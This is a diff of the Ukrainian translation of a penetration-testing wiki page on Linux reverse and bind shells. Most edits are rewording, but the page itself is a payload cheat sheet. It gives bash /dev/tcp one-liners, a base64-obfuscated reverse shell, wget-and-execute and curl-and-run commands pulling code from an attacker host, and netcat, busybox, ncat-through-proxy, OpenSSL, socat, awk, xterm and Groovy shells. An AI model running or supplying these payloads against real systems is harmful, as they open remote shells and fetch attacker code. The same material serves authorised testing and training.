@@ -1,14 +1,14 @@
-# Оболонки - Linux
+# <span class="translation-source-anchor" id="shells---linux"></span>Оболонки — Linux
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**Якщо у вас є запитання щодо будь-якої з цих оболонок, перевірте їх за допомогою** [**https://explainshell.com/**](https://explainshell.com/).<sup>[[9]](#references)</sup>
+Якщо у вас є запитання щодо будь-якої з цих оболонок, перевірити їх можна за допомогою [explainshell](https://explainshell.com/).<sup>[[9]](#references)</sup>
 
-## Повноцінний TTY
+## <span class="translation-source-anchor" id="full-tty"></span>Повноцінний TTY
 
-**Щойно ви отримаєте reverse shell,**[ **прочитайте цю сторінку, щоб отримати повноцінний TTY**](full-ttys.md)**.**
+**Щойно ви отримаєте зворотну оболонку**[ **прочитайте цю сторінку, щоб отримати повноцінний TTY**](full-ttys.md).
 
-Наведені нижче базові payload-и reverse shell також описані в шпаргалках HighOn.Coffee і PayloadsAllTheThings; перш ніж вибирати payload, перевірте, чи доступні на цільовій системі потрібний інтерпретатор і утиліти.<sup>[[1]](#references)[[4]](#references)</sup>
+Наведені нижче базові корисні навантаження для зворотної оболонки також описані в шпаргалках HighOn.Coffee та PayloadsAllTheThings; перш ніж вибирати варіант, перевірте наявність потрібного інтерпретатора й утиліт на цільовій системі.<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## Bash | sh
 
@@ -27,7 +27,7 @@ exec >&0
 
 Не забудьте перевірити й інші оболонки: sh, ash, bsh, csh, ksh, zsh, pdksh, tcsh і bash.
 
-### Shell із безпечними символами
+### <span class="translation-source-anchor" id="symbol-safe-shell"></span>Оболонка із безпечними символами
 
 ```bash
 #If you need a more stable connection do:
@@ -38,30 +38,30 @@ bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/<PORT> 0>&1'
 echo bm9odXAgYmFzaCAtYyAnYmFzaCAtaSA+JiAvZGV2L3RjcC8xMC44LjQuMTg1LzQ0NDQgMD4mMScK | base64 -d | bash 2>/dev/null
 ```
 
-#### Пояснення щодо shell
+#### <span class="translation-source-anchor" id="shell-explanation"></span>Пояснення щодо оболонки
 
-Наведені нижче пункти підсумовують задокументовану поведінку Bash під час інтерактивної роботи та перенаправлення:<sup>[[10]](#references)[[11]](#references)</sup>
+Нижче наведено короткий опис документованої поведінки Bash в інтерактивному режимі та під час перенаправлення:<sup>[[10]](#references)[[11]](#references)</sup>
 
-1. **`bash -i`**: Ця частина команди запускає інтерактивну (`-i`) оболонку Bash.
-2. **`>&`**: Ця частина команди — скорочений запис для **перенаправлення стандартного виводу** (`stdout`) і **стандартного потоку помилок** (`stderr`) **до одного й того самого місця призначення**.
-3. **`/dev/tcp/<ATTACKER-IP>/<PORT>`**: Це спеціальний файл, який **представляє TCP-з’єднання із зазначеною IP-адресою та портом**.
-   - **Перенаправивши вивід і потоки помилок до цього файлу**, команда фактично надсилає вивід інтерактивного сеансу shell на машину зловмисника.
-4. **`0>&1`**: Ця частина команди **перенаправляє стандартний ввід (`stdin`) до того самого місця призначення, що й стандартний вивід (`stdout`)**.
+1. **`bash -i`**: Ця частина команди запускає інтерактивну оболонку Bash (`-i`).
+2. **`>&`**: Ця частина команди — скорочений запис для **перенаправлення стандартного виводу** (`stdout`) і **стандартної помилки** (`stderr`) до **того самого призначення**.
+3. **`/dev/tcp/<ATTACKER-IP>/<PORT>`**: Це спеціальний файл, який **представляє TCP-з’єднання із вказаною IP-адресою та портом**.
+   - **Перенаправляючи потоки виводу й помилок до цього файлу**, команда фактично надсилає вивід інтерактивного сеансу оболонки на машину зловмисника.
+4. **`0>&1`**: Ця частина команди **перенаправляє стандартне введення (`stdin`) до того самого призначення, що й стандартний вивід (`stdout`)**.
 
-### Створення у файлі та виконання
+### <span class="translation-source-anchor" id="create-in-file-and-execute"></span>Створити у файлі й виконати
 
 ```bash
 echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.sh; bash /tmp/sh.sh;
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## Forward Shell
+## <span class="translation-source-anchor" id="forward-shell"></span>Оболонка прямого з’єднання
 
-Коли доступний RCE, але reverse shell блокує firewall, NAT або фільтрація вихідного трафіку, forward shell через канал RCE може забезпечити напівінтерактивний сеанс.<sup>[[12]](#references)</sup>
+Якщо доступне RCE, але зворотну оболонку блокує брандмауер, NAT або фільтрація вихідного трафіку, оболонка прямого з’єднання через канал RCE може забезпечити напівінтерактивний сеанс.<sup>[[12]](#references)</sup>
 
-Рекомендований для цього інструмент — [toboggan](https://github.com/n3rada/toboggan.git), який обгортає примітив виконання команд в інтерактивний сеанс.<sup>[[12]](#references)</sup>
+Для цього рекомендується інструмент [toboggan](https://github.com/n3rada/toboggan.git), який обгортає механізм виконання команд в інтерактивний сеанс.<sup>[[12]](#references)</sup>
 
-Щоб скористатися toboggan, створіть модуль Python, адаптований до контексту RCE цільової системи; його інтерфейс модуля очікує функцію `execute(command, timeout)`, яка повертає вивід команди.<sup>[[12]](#references)</sup> Наприклад, модуль `nix.py` може мати таку структуру:
+Щоб скористатися toboggan, створіть модуль Python, налаштований під контекст RCE цільової системи; інтерфейс модуля очікує функцію `execute(command, timeout)`, яка повертає вивід команди.<sup>[[12]](#references)</sup> Наприклад, модуль `nix.py` можна побудувати так:
 
 ```python3
 import jwt
@@ -87,23 +87,23 @@ def execute(command: str, timeout: float = None) -> str:
     return response.text
 ```
 
-Запустіть модуль, використовуючи поточний синтаксис командного рядка toboggan:<sup>[[12]](#references)</sup>
+Запустіть модуль за допомогою поточного формату командного рядка toboggan:<sup>[[12]](#references)</sup>
 
 ```shell
 toboggan nix.py
 ```
 
-Це запускає інтерактивний сеанс. Для вбудованого backend Burp Suite використовуйте `toboggan --request burp_request.xml`; для backend-обгортки команд використовуйте `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
+Це запускає інтерактивний сеанс. Для вбудованого бекенда Burp Suite використовуйте `toboggan --request burp_request.xml`; для бекенда-обгортки команд використовуйте `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
 
-Ще один варіант — реалізація forward-shell від `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
+Інший варіант — реалізація оболонки прямого з’єднання від `IppSec` [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
 
 Потрібно змінити такі частини:<sup>[[13]](#references)</sup>
 
 - URL вразливого хоста
-- Префікс і суфікс вашого payload (якщо є)
-- Спосіб надсилання payload (заголовки? дані? додаткова інформація?)
+- Префікс і суфікс вашого корисного навантаження (якщо є)
+- Спосіб надсилання корисного навантаження (заголовки? дані? додаткова інформація?)
 
-Після цього можна **надсилати команди** або скористатися командою **`upgrade`**, щоб отримати повноцінний PTY; реалізація опитує вивід з інтервалом приблизно 1,3 секунди.<sup>[[13]](#references)</sup>
+Після цього можна **надсилати команди** або скористатися **командою `upgrade`** , щоб отримати повноцінний PTY; реалізація опитує вивід приблизно кожні 1,3 секунди.<sup>[[13]](#references)</sup>
 
 ## Netcat
 
@@ -117,7 +117,7 @@ rm -f /tmp/bkpipe;mknod /tmp/bkpipe p;/bin/sh 0</tmp/bkpipe | nc <ATTACKER-IP> <
 
 ## BusyBox
 
-BusyBox об’єднує багато утиліт в один невеликий виконуваний файл і часто використовується в малих або вбудованих системах Linux. Якщо окремої утиліти `nc` немає, перевірте, чи доступна вона в BusyBox:<sup>[[8]](#references)[[19]](#references)</sup>
+BusyBox поєднує багато утиліт в одному невеликому виконуваному файлі й часто використовується в малих або вбудованих системах Linux. Якщо окремої програми `nc` немає, перевірте, чи доступна вона через BusyBox:<sup>[[8]](#references)[[19]](#references)</sup>
 
 ```bash
 busybox --list-full | grep -E '(^|/)nc$'
@@ -125,7 +125,7 @@ busybox nc <ATTACKER-IP> <PORT> -e /bin/sh
 busybox nc <ATTACKER-IP> <PORT> -e sh
 ```
 
-Якщо `busybox nc` є, але інтерактивне виконання працює нестабільно, адаптуйте шаблон FIFO з розділу `nc` для цього аплета:<sup>[[2]](#references)[[8]](#references)</sup>
+Якщо `busybox nc` доступна, але інтерактивне виконання працює нестабільно, адаптуйте шаблон із FIFO з розділу про `nc` для цього аплета:<sup>[[2]](#references)[[8]](#references)</sup>
 
 ```bash
 rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|busybox nc <ATTACKER-IP> <PORT> >/tmp/f
@@ -156,7 +156,7 @@ rm -f /tmp/bkpipe;mknod /tmp/bkpipe p;/bin/sh 0</tmp/bkpipe | telnet <ATTACKER-I
 while true; do nc -l <port>; done
 ```
 
-Використайте ту саму послідовність введення Enter/CTRL+D, описану в розділі Whois.<sup>[[3]](#references)</sup>
+Використайте ту саму послідовність введення Enter/CTRL+D, що описана в розділі Whois.<sup>[[3]](#references)</sup>
 
 **Жертва**
 
@@ -217,9 +217,9 @@ victim> ncat <ip> <port,eg.443> --ssl  -c  "bash -i 2>&1"
 attacker> ncat -l <port,eg.443> --ssl
 ```
 
-### Через явно заданий вихідний проксі
+### <span class="translation-source-anchor" id="through-an-explicit-outbound-proxy"></span>Через явний вихідний проксі-сервер
 
-Якщо ціль може підключитися до HTTP-проксі `CONNECT` або SOCKS, але не може встановити пряме TCP-з’єднання зі слухачем, використовуйте **Ncat** у режимі підключення. Проксі має дозволяти тунель до хоста й порту слухача; `CONNECT` лише пересилає байти після встановлення з’єднання, тому звичайна оболонка **не є** HTTP-трафіком і не стає зашифрованою лише через використання HTTP-проксі.<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
+Якщо ціль може підключитися до HTTP-проксі з підтримкою `CONNECT` або до SOCKS-проксі, але не може встановити пряме TCP-з’єднання з прослуховувачем, використайте **Ncat** у режимі підключення. Проксі має дозволяти тунель до хоста й порту слухача; `CONNECT` пересилає байти лише після встановлення з’єднання, тож звичайна оболонка — це **не** HTTP-трафік і вона не стає зашифрованою лише через використання HTTP-проксі.<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
 
 ```bash
 # Attacker: expose a listener reachable from the proxy
@@ -232,7 +232,7 @@ ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type http --exec "/bin/sh -i" <AT
 ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type socks5 --exec "/bin/sh -i" <ATTACKER_HOST> 443
 ```
 
-Для proxy з автентифікацією Ncat підтримує `--proxy-auth` або `NCAT_PROXY_AUTH` (останній варіант дає змогу не вказувати облікові дані в аргументах команди).<sup>[[23]](#references)</sup> За замовчуванням proxy самостійно визначає IP-адреси цільових хостів; використовуйте `--proxy-dns local` лише за потреби локального визначення адрес.<sup>[[23]](#references)</sup> Якщо proxy вимагає TLS або протоколів прикладного рівня, окрім `CONNECT`, використовуйте відповідний зашифрований транспорт, а не припускайте, що порт 443 маскує raw shell; див. [тунелювання та перенаправлення портів](../tunneling-and-port-forwarding.md) щодо транспорту на основі WebSocket.<sup>[[22]](#references)[[24]](#references)</sup>
+Для проксі з автентифікацією Ncat приймає `--proxy-auth` або `NCAT_PROXY_AUTH` (останній варіант дає змогу не передавати облікові дані в аргументах команди).<sup>[[23]](#references)</sup> За замовчуванням проксі самостійно розв’язує імена цільових хостів; використовуйте `--proxy-dns local` лише тоді, коли потрібне локальне розв’язання імен.<sup>[[23]](#references)</sup> Якщо проксі вимагає TLS або протоколи прикладного рівня, окрім `CONNECT`, використовуйте відповідний зашифрований транспорт, а не вважайте, що порт 443 маскує звичайну оболонку; див. [тунелювання та переадресацію портів](../tunneling-and-port-forwarding.md), щоб дізнатися про транспорт на основі WebSocket.<sup>[[22]](#references)[[24]](#references)</sup>
 
 ## Golang
 
@@ -294,7 +294,7 @@ or
 https://gitlab.com/0x4ndr3/blog/blob/master/JSgen/JSgen.py
 ```
 
-## Zsh (вбудований TCP)
+## <span class="translation-source-anchor" id="zsh-built-in-tcp"></span>Zsh (вбудований TCP)
 
 ```bash
 # Requires no external binaries; leverages zsh/net/tcp module
@@ -303,7 +303,7 @@ zsh -c 'zmodload zsh/net/tcp; ztcp <ATTACKER-IP> <PORT>; zsh -i <&$REPLY >&$REPL
 
 ## Rustcat (rcat)
 
-[https://github.com/robiot/rustcat](https://github.com/robiot/rustcat) – сучасний слухач на кшталт netcat, написаний на Rust.<sup>[[5]](#references)</sup>
+[https://github.com/robiot/rustcat](https://github.com/robiot/rustcat) – сучасний слухач, схожий на netcat, написаний мовою Rust.<sup>[[5]](#references)</sup>
 
 ```bash
 # Attacker – interactive listener with history & tab-completion
@@ -315,13 +315,13 @@ curl -L https://github.com/robiot/rustcat/releases/download/v3.0.0/rcat-v3.0.0-l
   && /tmp/rcat connect -s /bin/bash <ATTACKER-IP> 55600
 ```
 
-Можливості, описані в проєкті:<sup>[[5]](#references)</sup>
+Серед функцій, задокументованих проєктом:<sup>[[5]](#references)</sup>
 - Історія команд і автодоповнення в інтерактивному режимі
-- `-s` для вибору виконуваного файла оболонки, який використовує `connect`
+- `-s` — вибір виконуваного файла оболонки, який використовує `connect`
 
 ## pwncat-cs
 
-Якщо у вас уже є **будь-який raw reverse shell**, але потрібен listener, який може налаштувати зручнішу сесію, `pwncat-cs` може обробити підключення та спробувати створити віддалений PTY.<sup>[[7]](#references)</sup>
+Якщо у вас уже є **будь-яка необроблена зворотна оболонка** , але потрібен слухач, який налаштує зручніший сеанс, `pwncat-cs` може обробити з’єднання та спробувати створити віддалений PTY.<sup>[[7]](#references)</sup>
 
 ```bash
 # Attacker - catch a plain reverse shell and auto-upgrade it when possible
@@ -332,11 +332,11 @@ pwncat-cs -lp 4444
 bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/4444 0>&1'
 ```
 
-Він також підтримує **зашифровані** канали `ssl-bind` і `ssl-connect`, тож його можна поєднати з payloads `ncat --ssl` або `socat OPENSSL:`, коли потрібне шифрування трафіку.<sup>[[7]](#references)</sup>
+Також підтримуються **зашифровані** канали `ssl-bind` і `ssl-connect`, тож їх можна поєднати з корисним навантаженням `ncat --ssl` або `socat OPENSSL:`, коли потрібне шифрування транспорту.<sup>[[7]](#references)</sup>
 
-## revsh (encrypted & pivot-ready)
+## <span class="translation-source-anchor" id="revsh-encrypted--pivot-ready"></span>revsh (з шифруванням і підтримкою переходу між мережами)
 
-`revsh` — це компактний C-клієнт/сервер, який забезпечує повноцінний TTY через **зашифрований тунель Diffie–Hellman** і за бажанням може підключати інтерфейс **TUN/TAP** для pivoting у стилі reverse VPN.<sup>[[6]](#references)</sup>
+`revsh` — це невеликий клієнт-сервер на C, який забезпечує повноцінний TTY через **зашифрований тунель Діффі—Геллмана** і за бажанням може під’єднати інтерфейс **TUN/TAP** для переходу між мережами, подібного до VPN.<sup>[[6]](#references)</sup>
 
 ```bash
 # Build after preparing the OpenSSL dependency as described in the repository README
@@ -349,16 +349,16 @@ revsh -c 0.0.0.0:443
 ./revsh <ATTACKER-IP>:443
 ```
 
-Корисні прапорці, описані в `revsh`, включають:<sup>[[6]](#references)</sup>
-- `-b`: режим bind-shell (увімкніть його на обох кінцях)
-- `-D [LHOST:]LPORT` або `-B [RHOST:]RPORT`: динамічне перенаправлення SOCKS 4/4a/5
-- `-x`: вимкнути автоматичне налаштування проксі, зокрема стандартне налаштування TUN/TAP
+Серед корисних параметрів, задокументованих для `revsh`:<sup>[[6]](#references)</sup>
+- `-b`: режим оболонки з прив’язуванням порту (увімкніть його на обох кінцях)
+- `-D [LHOST:]LPORT` або `-B [RHOST:]RPORT`: динамічна переадресація SOCKS 4/4a/5
+- `-x`: вимкнути автоматичне налаштування проксі, зокрема налаштування TUN/TAP за замовчуванням
 
-Зашифрований тунель не дає передавати трафік shell у відкритому вигляді, але сам по собі не обходить мережеві політики.<sup>[[6]](#references)</sup>
+Зашифрований тунель не дає передавати трафік оболонки у відкритому вигляді, але сам по собі не обходить мережеві політики.<sup>[[6]](#references)</sup>
 
 ## OpenSSL
 
-У цьому розділі використовуються команди OpenSSL `req`, `s_server` і `s_client` для створення сертифіката й передавання shell через TLS.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
+У цьому розділі використовуються команди OpenSSL `req`, `s_server` і `s_client`, щоб створити сертифікат і передати оболонку через TLS.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
 
 Зловмисник (Kali)
 
@@ -377,7 +377,7 @@ mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -connect <ATT
 mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -servername <DOMAIN> -verify_return_error -verify_hostname <DOMAIN> -connect <ATTACKER_IP>:<PORT> >/tmp/.s; rm /tmp/.s
 ```
 
-Ви все ще можете використовувати класичний шаблон із **двома слухачами**, якщо потрібні окремі канали введення/виведення.<sup>[[16]](#references)[[17]](#references)</sup>
+Якщо вам потрібні окремі канали введення та виведення, можна й надалі використовувати класичну схему з **двома слухачами** .<sup>[[16]](#references)[[17]](#references)</sup>
 
 ```bash
 #Linux
@@ -391,14 +391,14 @@ openssl.exe s_client -quiet -connect <ATTACKER_IP>:<PORT1>|cmd.exe|openssl s_cli
 
 [https://github.com/andrew-d/static-binaries](https://github.com/andrew-d/static-binaries)
 
-### Bind shell
+### <span class="translation-source-anchor" id="bind-shell"></span>Оболонка з прослуховуванням порту
 
 ```bash
 victim> socat TCP-LISTEN:1337,reuseaddr,fork EXEC:bash,pty,stderr,setsid,sigint,sane
 attacker> socat FILE:`tty`,raw,echo=0 TCP:<victim_ip>:1337
 ```
 
-### Reverse shell
+### <span class="translation-source-anchor" id="reverse-shell"></span>Зворотна оболонка
 
 ```bash
 attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
@@ -419,7 +419,7 @@ awk 'BEGIN {s = "/inet/tcp/0/<IP>/<PORT>"; while(42) { do{ printf "shell>" |& s;
 while true; do nc -l 79; done
 ```
 
-Щоб надіслати команду, введіть її, натисніть Enter, а потім CTRL+D (щоб зупинити STDIN).<sup>[[3]](#references)</sup>
+Щоб надіслати команду, введіть її, натисніть Enter, а потім CTRL+D (щоб припинити введення зі STDIN).<sup>[[3]](#references)</sup>
 
 **Жертва**
 
@@ -456,13 +456,13 @@ BEGIN {
 
 ## Xterm
 
-Ця команда спробує підключитися до вашої системи через порт 6001.<sup>[[2]](#references)</sup>
+Буде виконано спробу підключення до вашої системи через порт 6001.<sup>[[2]](#references)</sup>
 
 ```bash
 xterm -display 10.0.0.1:1
 ```
 
-Щоб перехопити reverse shell, використовуйте X server, що прослуховує порт 6001, як показано нижче.<sup>[[2]](#references)</sup>
+Щоб перехопити зворотну оболонку, запустіть X-сервер, що прослуховує порт 6001, як показано нижче.<sup>[[2]](#references)</sup>
 
 ```bash
 # Authorize host
@@ -473,7 +473,7 @@ Xnest :1
 
 ## Groovy
 
-від [frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76). ПРИМІТКА: Java reverse shell також працює з Groovy.<sup>[[18]](#references)</sup>
+від [frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76). ПРИМІТКА: Java-зворотна оболонка також працює з Groovy.<sup>[[18]](#references)</sup>
 
 ```bash
 String host="localhost";
@@ -484,13 +484,13 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 
 ## <span class="translation-source-anchor" id="references"></span>Джерела
 
-- [1] [Пам’ятка Reverse Shell: PHP, ASP, Netcat, Bash і Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
-- [2] [Пам’ятка Reverse Shell](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
-- [3] [Використання Whois і Finger для Reverse Shell](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
-- [4] [PayloadsAllTheThings — пам’ятка Reverse Shell](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
-- [5] [rustcat — сучасний слухач портів і Reverse Shell](https://github.com/robiot/rustcat)
-- [6] [revsh — Reverse Shell із підтримкою термінала, тунелюванням даних і розширеними можливостями pivoting](https://github.com/emptymonkey/revsh)
-- [7] [pwncat (pwncat-cs) — платформа post-exploitation](https://github.com/calebstewart/pwncat)
+- [1] [Пам’ятка зі зворотних оболонок: PHP, ASP, Netcat, Bash і Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
+- [2] [Пам’ятка зі зворотних оболонок](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
+- [3] [Використання Whois і Finger для зворотних оболонок](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
+- [4] [PayloadsAllTheThings — шпаргалка зі зворотних оболонок](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- [5] [rustcat — сучасний слухач портів і зворотна оболонка](https://github.com/robiot/rustcat)
+- [6] [revsh — зворотна оболонка з підтримкою термінала, тунелюванням даних і розширеними можливостями pivoting](https://github.com/emptymonkey/revsh)
+- [7] [pwncat (pwncat-cs) — платформа для постексплуатації](https://github.com/calebstewart/pwncat)
 - [8] [busybox | GTFOBins](https://gtfobins.org/gtfobins/busybox/)
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Довідник Bash: перенаправлення](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
@@ -501,10 +501,10 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
 - [17] [openssl-s_client](https://docs.openssl.org/master/man1/openssl-s_client/)
-- [18] [Reverse Shell на чистому Groovy/Java](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
+- [18] [Реверсивна оболонка на чистому Groovy/Java](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
 - [19] [BusyBox](https://busybox.net/about.html)
-- [20] [Проксіювання через Ncat](https://nmap.org/ncat/guide/ncat-proxy.html)
-- [21] [Виконання команд через Ncat](https://nmap.org/ncat/guide/ncat-exec.html)
+- [20] [Проксіювання Ncat](https://nmap.org/ncat/guide/ncat-proxy.html)
+- [21] [Виконання команд у Ncat](https://nmap.org/ncat/guide/ncat-exec.html)
 - [22] [RFC 9110: CONNECT](https://www.rfc-editor.org/rfc/rfc9110.html#section-9.3.6)
 - [23] [Довідник Ncat](https://nmap.org/book/ncat-man.html)
 - [24] [README wstunnel](https://github.com/erebe/wstunnel/blob/main/README.md)
